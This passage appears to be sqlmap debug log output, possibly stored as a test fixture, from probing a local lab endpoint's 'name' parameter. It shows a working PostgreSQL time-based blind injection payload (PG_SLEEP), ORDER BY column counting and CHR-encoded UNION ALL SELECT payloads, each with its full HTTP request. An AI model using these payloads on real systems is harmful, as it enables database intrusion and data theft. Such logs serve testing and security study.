+[09:55:50] [DEBUG] skipping test 'MySQL >= 5.0.12 OR time-based blind (query SLEEP - comment)' because its declared DBMS is different than identified
+[09:55:50] [DEBUG] skipping test 'MySQL < 5.0.12 AND time-based blind (BENCHMARK)' because its declared DBMS is different than identified
+[09:55:50] [DEBUG] skipping test 'MySQL > 5.0.12 AND time-based blind (heavy query)' because its declared DBMS is different than identified
+[09:55:50] [DEBUG] skipping test 'MySQL < 5.0.12 OR time-based blind (BENCHMARK)' because its declared DBMS is different than identified
+[09:55:50] [DEBUG] skipping test 'MySQL > 5.0.12 OR time-based blind (heavy query)' because its declared DBMS is different than identified
+[09:55:50] [DEBUG] skipping test 'MySQL < 5.0.12 AND time-based blind (BENCHMARK - comment)' because its declared DBMS is different than identified
+[09:55:50] [DEBUG] skipping test 'MySQL > 5.0.12 AND time-based blind (heavy query - comment)' because its declared DBMS is different than identified
+[09:55:50] [DEBUG] skipping test 'MySQL < 5.0.12 OR time-based blind (BENCHMARK - comment)' because its declared DBMS is different than identified
+[09:55:50] [DEBUG] skipping test 'MySQL > 5.0.12 OR time-based blind (heavy query - comment)' because its declared DBMS is different than identified
+[09:55:50] [DEBUG] skipping test 'MySQL >= 5.0.12 RLIKE time-based blind' because its declared DBMS is different than identified
+[09:55:50] [DEBUG] skipping test 'MySQL >= 5.0.12 RLIKE time-based blind (comment)' because its declared DBMS is different than identified
+[09:55:50] [DEBUG] skipping test 'MySQL >= 5.0.12 RLIKE time-based blind (query SLEEP)' because its declared DBMS is different than identified
+[09:55:50] [DEBUG] skipping test 'MySQL >= 5.0.12 RLIKE time-based blind (query SLEEP - comment)' because its declared DBMS is different than identified
+[09:55:50] [DEBUG] skipping test 'MySQL AND time-based blind (ELT)' because its declared DBMS is different than identified
+[09:55:50] [DEBUG] skipping test 'MySQL OR time-based blind (ELT)' because its declared DBMS is different than identified
+[09:55:50] [DEBUG] skipping test 'MySQL AND time-based blind (ELT - comment)' because its declared DBMS is different than identified
+[09:55:50] [DEBUG] skipping test 'MySQL OR time-based blind (ELT - comment)' because its declared DBMS is different than identified
+[09:55:50] [INFO] testing 'PostgreSQL > 8.1 AND time-based blind'
+[09:55:50] [PAYLOAD] Widget' AND 5356=(SELECT 5356 FROM PG_SLEEP(5))-- aNVX
+[09:55:50] [TRAFFIC OUT] HTTP request [#41]:
+GET /stacked?name=Widget%27%20AND%205356%3D%28SELECT%205356%20FROM%20PG_SLEEP%285%29%29--%20aNVX HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:55] [PAYLOAD] Widget' AND 5356=(SELECT 5356 FROM PG_SLEEP(0))-- aNVX
+[09:55:55] [TRAFFIC OUT] HTTP request [#42]:
+GET /stacked?name=Widget%27%20AND%205356%3D%28SELECT%205356%20FROM%20PG_SLEEP%280%29%29--%20aNVX HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:55:55] [PAYLOAD] Widget' AND 5356=(SELECT 5356 FROM PG_SLEEP(5))-- aNVX
+[09:55:55] [TRAFFIC OUT] HTTP request [#43]:
+GET /stacked?name=Widget%27%20AND%205356%3D%28SELECT%205356%20FROM%20PG_SLEEP%285%29%29--%20aNVX HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [INFO] GET parameter 'name' appears to be 'PostgreSQL > 8.1 AND time-based blind' injectable 
+[09:56:00] [DEBUG] skipping test 'PostgreSQL > 8.1 OR time-based blind' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'PostgreSQL > 8.1 AND time-based blind (comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'PostgreSQL > 8.1 OR time-based blind (comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'PostgreSQL AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'PostgreSQL OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'PostgreSQL AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'PostgreSQL OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Microsoft SQL Server/Sybase time-based blind (IF)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Microsoft SQL Server/Sybase time-based blind (IF - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Microsoft SQL Server/Sybase AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Microsoft SQL Server/Sybase OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Microsoft SQL Server/Sybase AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Microsoft SQL Server/Sybase OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Oracle AND time-based blind' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Oracle OR time-based blind' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Oracle AND time-based blind (comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Oracle OR time-based blind (comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Oracle AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Oracle OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Oracle AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Oracle OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'IBM DB2 AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'IBM DB2 OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'IBM DB2 AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'IBM DB2 OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'SQLite > 2.0 AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'SQLite > 2.0 OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'SQLite > 2.0 AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'SQLite > 2.0 OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'CUBRID AND time-based blind (SLEEP)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'CUBRID OR time-based blind (SLEEP)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Firebird >= 2.0 AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Firebird >= 2.0 OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Firebird >= 2.0 AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Firebird >= 2.0 OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'SAP MaxDB AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'SAP MaxDB OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'SAP MaxDB AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'SAP MaxDB OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'HSQLDB >= 1.7.2 AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'HSQLDB >= 1.7.2 OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'HSQLDB >= 1.7.2 AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'HSQLDB >= 1.7.2 OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'HSQLDB > 2.0 AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'HSQLDB > 2.0 OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'HSQLDB > 2.0 AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'HSQLDB > 2.0 OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Informix AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Informix OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Informix AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Informix OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'ClickHouse AND time-based blind (sleepEachRow)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'ClickHouse OR time-based blind (sleepEachRow)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'ClickHouse AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'ClickHouse OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL >= 5.1 time-based blind (heavy query) - PROCEDURE ANALYSE (EXTRACTVALUE)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL >= 5.1 time-based blind (heavy query - comment) - PROCEDURE ANALYSE (EXTRACTVALUE)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL >= 5.0.12 time-based blind - Parameter replace' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL >= 5.0.12 time-based blind - Parameter replace (substraction)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL < 5.0.12 time-based blind - Parameter replace (BENCHMARK)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL > 5.0.12 time-based blind - Parameter replace (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL time-based blind - Parameter replace (bool)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL time-based blind - Parameter replace (ELT)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL time-based blind - Parameter replace (MAKE_SET)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'PostgreSQL > 8.1 time-based blind - Parameter replace' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'PostgreSQL time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Microsoft SQL Server/Sybase time-based blind - Parameter replace (heavy queries)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Oracle time-based blind - Parameter replace (DBMS_SESSION.SLEEP)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Oracle time-based blind - Parameter replace (DBMS_LOCK.SLEEP)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Oracle time-based blind - Parameter replace (DBMS_PIPE.RECEIVE_MESSAGE)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Oracle time-based blind - Parameter replace (heavy queries)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'SQLite > 2.0 time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Firebird time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'SAP MaxDB time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'IBM DB2 time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'HSQLDB >= 1.7.2 time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'HSQLDB > 2.0 time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Informix time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL >= 5.0.12 time-based blind - ORDER BY, GROUP BY clause' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'MySQL < 5.0.12 time-based blind - ORDER BY, GROUP BY clause (BENCHMARK)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'PostgreSQL > 8.1 time-based blind - ORDER BY, GROUP BY clause' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'PostgreSQL time-based blind - ORDER BY, GROUP BY clause (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Microsoft SQL Server/Sybase time-based blind - ORDER BY clause (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Oracle time-based blind - ORDER BY, GROUP BY clause (DBMS_SESSION.SLEEP)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Oracle time-based blind - ORDER BY, GROUP BY clause (DBMS_LOCK.SLEEP)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Oracle time-based blind - ORDER BY, GROUP BY clause (DBMS_PIPE.RECEIVE_MESSAGE)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'Oracle time-based blind - ORDER BY, GROUP BY clause (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'HSQLDB >= 1.7.2 time-based blind - ORDER BY, GROUP BY clause (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'HSQLDB > 2.0 time-based blind - ORDER BY, GROUP BY clause (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'SAP HANA AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'SAP HANA OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'SAP HANA AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:56:00] [DEBUG] skipping test 'SAP HANA time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:56:00] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'
+[09:56:00] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found
+[09:56:00] [PAYLOAD] Widget' ORDER BY 1-- dmGw
+[09:56:00] [TRAFFIC OUT] HTTP request [#44]:
+GET /stacked?name=Widget%27%20ORDER%20BY%201--%20dmGw HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [PAYLOAD] Widget' ORDER BY 7036-- keXf
+[09:56:00] [TRAFFIC OUT] HTTP request [#45]:
+GET /stacked?name=Widget%27%20ORDER%20BY%207036--%20keXf HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test
+[09:56:00] [PAYLOAD] Widget' ORDER BY 10-- oAms
+[09:56:00] [TRAFFIC OUT] HTTP request [#46]:
+GET /stacked?name=Widget%27%20ORDER%20BY%2010--%20oAms HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [PAYLOAD] Widget' ORDER BY 6-- zclk
+[09:56:00] [TRAFFIC OUT] HTTP request [#47]:
+GET /stacked?name=Widget%27%20ORDER%20BY%206--%20zclk HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [PAYLOAD] Widget' ORDER BY 4-- rvRp
+[09:56:00] [TRAFFIC OUT] HTTP request [#48]:
+GET /stacked?name=Widget%27%20ORDER%20BY%204--%20rvRp HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [PAYLOAD] Widget' ORDER BY 3-- TGGr
+[09:56:00] [TRAFFIC OUT] HTTP request [#49]:
+GET /stacked?name=Widget%27%20ORDER%20BY%203--%20TGGr HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [PAYLOAD] Widget' ORDER BY 2-- FdGF
+[09:56:00] [TRAFFIC OUT] HTTP request [#50]:
+GET /stacked?name=Widget%27%20ORDER%20BY%202--%20FdGF HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [INFO] target URL appears to have 2 columns in query
+[09:56:00] [PAYLOAD] Widget' UNION ALL SELECT NULL,(CHR(113)||CHR(98)||CHR(106)||CHR(122)||CHR(113))||(CHR(65)||CHR(107)||CHR(89)||CHR(111)||CHR(116)||CHR(97)||CHR(109)||CHR(79)||CHR(85)||CHR(68)||CHR(77)||CHR(89)||CHR(104)||CHR(89)||CHR(75)||CHR(84)||CHR(119)||CHR(111)||CHR(84)||CHR(83)||CHR(100)||CHR(78)||CHR(97)||CHR(121)||CHR(105)||CHR(107)||CHR(109)||CHR(119)||CHR(117)||CHR(70)||CHR(68)||CHR(90)||CHR(120)||CHR(121)||CHR(97)||CHR(81)||CHR(74)||CHR(102)||CHR(65)||CHR(110))||(CHR(113)||CHR(107)||CHR(120)||CHR(118)||CHR(113))-- XoVm
+[09:56:00] [TRAFFIC OUT] HTTP request [#51]:
+GET /stacked?name=Widget%27%20UNION%20ALL%20SELECT%20NULL%2C%28CHR%28113%29%7C%7CCHR%2898%29%7C%7CCHR%28106%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29%7C%7C%28CHR%2865%29%7C%7CCHR%28107%29%7C%7CCHR%2889%29%7C%7CCHR%28111%29%7C%7CCHR%28116%29%7C%7CCHR%2897%29%7C%7CCHR%28109%29%7C%7CCHR%2879%29%7C%7CCHR%2885%29%7C%7CCHR%2868%29%7C%7CCHR%2877%29%7C%7CCHR%2889%29%7C%7CCHR%28104%29%7C%7CCHR%2889%29%7C%7CCHR%2875%29%7C%7CCHR%2884%29%7C%7CCHR%28119%29%7C%7CCHR%28111%29%7C%7CCHR%2884%29%7C%7CCHR%2883%29%7C%7CCHR%28100%29%7C%7CCHR%2878%29%7C%7CCHR%2897%29%7C%7CCHR%28121%29%7C%7CCHR%28105%29%7C%7CCHR%28107%29%7C%7CCHR%28109%29%7C%7CCHR%28119%29%7C%7CCHR%28117%29%7C%7CCHR%2870%29%7C%7CCHR%2868%29%7C%7CCHR%2890%29%7C%7CCHR%28120%29%7C%7CCHR%28121%29%7C%7CCHR%2897%29%7C%7CCHR%2881%29%7C%7CCHR%2874%29%7C%7CCHR%28102%29%7C%7CCHR%2865%29%7C%7CCHR%28110%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28120%29%7C%7CCHR%28118%29%7C%7CCHR%28113%29%29--%20XoVm HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [PAYLOAD] Widget' UNION ALL SELECT (CHR(113)||CHR(98)||CHR(106)||CHR(122)||CHR(113))||(CHR(68)||CHR(83)||CHR(77)||CHR(105)||CHR(83)||CHR(97)||CHR(119)||CHR(81)||CHR(97)||CHR(72)||CHR(117)||CHR(117)||CHR(112)||CHR(110)||CHR(114)||CHR(65)||CHR(75)||CHR(73)||CHR(88)||CHR(87)||CHR(115)||CHR(79)||CHR(119)||CHR(106)||CHR(89)||CHR(121)||CHR(84)||CHR(84)||CHR(100)||CHR(75)||CHR(73)||CHR(109)||CHR(81)||CHR(79)||CHR(100)||CHR(121)||CHR(81)||CHR(121)||CHR(111)||CHR(70))||(CHR(113)||CHR(107)||CHR(120)||CHR(118)||CHR(113)),NULL-- Ztuu
+[09:56:00] [TRAFFIC OUT] HTTP request [#52]:
+GET /stacked?name=Widget%27%20UNION%20ALL%20SELECT%20%28CHR%28113%29%7C%7CCHR%2898%29%7C%7CCHR%28106%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29%7C%7C%28CHR%2868%29%7C%7CCHR%2883%29%7C%7CCHR%2877%29%7C%7CCHR%28105%29%7C%7CCHR%2883%29%7C%7CCHR%2897%29%7C%7CCHR%28119%29%7C%7CCHR%2881%29%7C%7CCHR%2897%29%7C%7CCHR%2872%29%7C%7CCHR%28117%29%7C%7CCHR%28117%29%7C%7CCHR%28112%29%7C%7CCHR%28110%29%7C%7CCHR%28114%29%7C%7CCHR%2865%29%7C%7CCHR%2875%29%7C%7CCHR%2873%29%7C%7CCHR%2888%29%7C%7CCHR%2887%29%7C%7CCHR%28115%29%7C%7CCHR%2879%29%7C%7CCHR%28119%29%7C%7CCHR%28106%29%7C%7CCHR%2889%29%7C%7CCHR%28121%29%7C%7CCHR%2884%29%7C%7CCHR%2884%29%7C%7CCHR%28100%29%7C%7CCHR%2875%29%7C%7CCHR%2873%29%7C%7CCHR%28109%29%7C%7CCHR%2881%29%7C%7CCHR%2879%29%7C%7CCHR%28100%29%7C%7CCHR%28121%29%7C%7CCHR%2881%29%7C%7CCHR%28121%29%7C%7CCHR%28111%29%7C%7CCHR%2870%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28120%29%7C%7CCHR%28118%29%7C%7CCHR%28113%29%29%2CNULL--%20Ztuu HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:56:00] [WARNING] reflective value(s) found and filtering out
+[09:56:00] [PAYLOAD] Widget' UNION ALL SELECT (CHR(113)||CHR(98)||CHR(106)||CHR(122)||CHR(113))||(CHR(68)||CHR(83)||CHR(77)||CHR(105)||CHR(83)||CHR(97)||CHR(119)||CHR(81)||CHR(97)||CHR(72)||CHR(117)||CHR(117)||CHR(112)||CHR(110)||CHR(114)||CHR(65)||CHR(75)||CHR(73)||CHR(88)||CHR(87)||CHR(115)||CHR(79)||CHR(119)||CHR(106)||CHR(89)||CHR(121)||CHR(84)||CHR(84)||CHR(100)||CHR(75)||CHR(73)||CHR(109)||CHR(81)||CHR(79)||CHR(100)||CHR(121)||CHR(81)||CHR(121)||CHR(111)||CHR(70))||(CHR(113)||CHR(107)||CHR(120)||CHR(118)||CHR(113)),NULL UNION ALL SELECT (CHR(113)||CHR(98)||CHR(106)||CHR(122)||CHR(113))||(CHR(109)||CHR(80)||CHR(86)||CHR(72)||CHR(100)||CHR(78)||CHR(77)||CHR(66)||CHR(100)||CHR(114)||CHR(102)||CHR(112)||CHR(71)||CHR(103)||CHR(80)||CHR(82)||CHR(78)||CHR(97)||CHR(117)||CHR(112)||CHR(86)||CHR(108)||CHR(98)||CHR(80)||CHR(115)||CHR(120)||CHR(117)||CHR(66)||CHR(82)||CHR(69)||CHR(121)||CHR(112)||CHR(85)||CHR(97)||CHR(117)||CHR(104)||CHR(90)||CHR(104)||CHR(69)||CHR(78))||(CHR(113)||CHR(107)||CHR(120)||CHR(118)||CHR(113)),NULL-- zbAL
+[09:56:00] [TRAFFIC OUT] HTTP request [#53]:
+GET /stacked?name=Widget%27%20UNION%20ALL%20SELECT%20%28CHR%28113%29%7C%7CCHR%2898%29%7C%7CCHR%28106%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29%7C%7C%28CHR%2868%29%7C%7CCHR%2883%29%7C%7CCHR%2877%29%7C%7CCHR%28105%29%7C%7CCHR%2883%29%7C%7CCHR%2897%29%7C%7CCHR%28119%29%7C%7CCHR%2881%29%7C%7CCHR%2897%29%7C%7CCHR%2872%29%7C%7CCHR%28117%29%7C%7CCHR%28117%29%7C%7CCHR%28112%29%7C%7CCHR%28110%29%7C%7CCHR%28114%29%7C%7CCHR%2865%29%7C%7CCHR%2875%29%7C%7CCHR%2873%29%7C%7CCHR%2888%29%7C%7CCHR%2887%29%7C%7CCHR%28115%29%7C%7CCHR%2879%29%7C%7CCHR%28119%29%7C%7CCHR%28106%29%7C%7CCHR%2889%29%7C%7CCHR%28121%29%7C%7CCHR%2884%29%7C%7CCHR%2884%29%7C%7CCHR%28100%29%7C%7CCHR%2875%29%7C%7CCHR%2873%29%7C%7CCHR%28109%29%7C%7CCHR%2881%29%7C%7CCHR%2879%29%7C%7CCHR%28100%29%7C%7CCHR%28121%29%7C%7CCHR%2881%29%7C%7CCHR%28121%29%7C%7CCHR%28111%29%7C%7CCHR%2870%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28120%29%7C%7CCHR%28118%29%7C%7CCHR%28113%29%29%2CNULL%20UNION%20ALL%20SELECT%20%28CHR%28113%29%7C%7CCHR%2898%29%7C%7CCHR%28106%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29%7C%7C%28CHR%28109%29%7C%7CCHR%2880%29%7C%7CCHR%2886%29%7C%7CCHR%2872%29%7C%7CCHR%28100%29%7C%7CCHR%2878%29%7C%7CCHR%2877%29%7C%7CCHR%2866%29%7C%7CCHR%28100%29%7C%7CCHR%28114%29%7C%7CCHR%28102%29%7C%7CCHR%28112%29%7C%7CCHR%2871%29%7C%7CCHR%28103%29%7C%7CCHR%2880%29%7C%7CCHR%2882%29%7C%7CCHR%2878%29%7C%7CCHR%2897%29%7C%7CCHR%28117%29%7C%7CCHR%28112%29%7C%7CCHR%2886%29%7C%7CCHR%28108%29%7C%7CCHR%2898%29%7C%7CCHR%2880%29%7C%7CCHR%28115%29%7C%7CCHR%28120%29%7C%7CCHR%28117%29%7C%7CCHR%2866%29%7C%7CCHR%2882%29%7C%7CCHR%2869%29%7C%7CCHR%28121%29%7C%7CCHR%28112%29%7C%7CCHR%2885%29%7C%7CCHR%2897%29%7C%7CCHR%28117%29%7C%7CCHR%28104%29%7C%7CCHR%2890%29%7C%7CCHR%28104%29%7C%7CCHR%2869%29%7C%7CCHR%2878%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28120%29%7C%7CCHR%28118%29%7C%7CCHR%28113%29%29%2CNULL--%20zbAL HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8091/stacked
+Host: 127.0.0.1:8091
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
